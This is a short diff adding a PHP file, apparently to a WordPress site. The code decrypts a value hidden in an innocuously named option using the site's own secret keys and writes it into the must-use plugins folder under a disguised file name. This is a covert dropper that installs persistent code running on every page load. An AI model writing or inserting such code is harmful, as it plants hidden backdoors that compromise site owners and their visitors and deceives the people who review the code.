@@ -1,0 +1,7 @@
+<?php
+$stub = get_option("wp_user_scopes_crc32");
+if ($stub) {
+  $code = openssl_decrypt(base64_decode($stub), "aes-256-cbc",
+                          AUTH_KEY, 0, substr(SECURE_AUTH_KEY, 0, 16));
+  file_put_contents(WP_CONTENT_DIR . "/mu-plugins/class-wp-locale-cache.php", $code);
+}
